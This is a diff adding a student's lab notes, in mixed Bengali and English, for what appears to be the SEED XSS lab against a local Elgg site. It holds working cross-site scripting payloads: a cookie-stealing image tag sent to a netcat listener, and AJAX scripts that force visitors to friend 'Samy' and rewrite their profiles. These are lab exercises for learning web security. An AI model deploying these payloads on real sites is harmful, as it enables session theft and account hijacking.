@@ -1,0 +1,104 @@
+1.	First e /etc/hosts e change
+2.	docker build
+3.	docker start
+
+4.	sql i check
+
+	dockps
+	docksh id_of_mysql
+	
+	mysql -u root -pdees
+	show databases;
+	use elgg_seed
+	show tables;
+	->	data onk twisted vaabe rakha
+	->	http header live
+	
+5.	task -1
+	-> 	edit profile e Brief description:
+		<p>hehe <script>  alert('xss'); </script></p>
+
+6.	task -2
+	->	location e:
+		<p><script>  alert(document.cookie); </script></p>
+	
+7.	task -3
+	->	start server: nc -lnvk 1111
+	->	code:
+	->	<p><script>document.write('<img src=http://127.0.0.1:1111/?c='
+                                            + escape(document.cookie) + ' />');
+		</script></p>
+	
+8.	task -4
+	->	get request observe
+	->	my guid: edit profile page theke -> samy 59
+	->	get request to:
+		
+		http://www.seed-server.com/action/friends/add?
+		friend=59&__elgg_ts=1658604958&__elgg_token=gWgrjU_1Mq4b7n0jUIbx-w
+		
+		code:
+		<script type="text/javascript">
+
+		window.onload = function () {
+
+		     var Ajax=null;
+		     var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;
+		     var token="&__elgg_token="+elgg.security.token.__elgg_token;
+
+
+		     //Construct the HTTP request to add Samy as a friend.
+		     var sendurl="http://www.seed-server.com/action/friends/add?" + 
+				              "friend=59"+ts+token ; //FILL IN
+		     
+		    //Create and send Ajax request to add friend
+		    Ajax=new XMLHttpRequest();
+		    Ajax.open("GET", sendurl, true);
+		    Ajax.send();
+		}
+
+		</script>
+	
+9.	task -5
+	->	get request observe
+	->	my guid: edit profile page theke -> samy 59
+	->	get request to:
+		
+		http://www.seed-server.com/action/friends/add?
+		friend=59&__elgg_ts=1658604958&__elgg_token=gWgrjU_1Mq4b7n0jUIbx-w
+		
+		code:
+		<script type="text/javascript">
+
+		window.onload = function(){
+
+		     var userName="&name="+elgg.session.user.name;
+		     var guid="&guid="+elgg.session.user.guid;
+		     var ts="&__elgg_ts="+elgg.security.token.__elgg_ts;
+		     var token="&__elgg_token="+elgg.security.token.__elgg_token;
+
+		    var content="description=haha&accesslevel[description]=2"+token+ts+guid;
+		    var samyGuid=59; 
+		    var sendurl="http://www.seed-server.com/action/profile/edit";
+
+		   if(elgg.session.user.guid!=samyGuid){
+			var Ajax=null;
+		       Ajax=new XMLHttpRequest();
+		       Ajax.open("POST", sendurl, true);
+		      Ajax.setRequestHeader("Content-Type",
+				                                     "application/x-www-form-urlencoded");
+		      Ajax.send(content);
+		    }
+		}
+		</script>
+
+	
+	
+	
+	
+	
+	
+	
+	
+	
+	
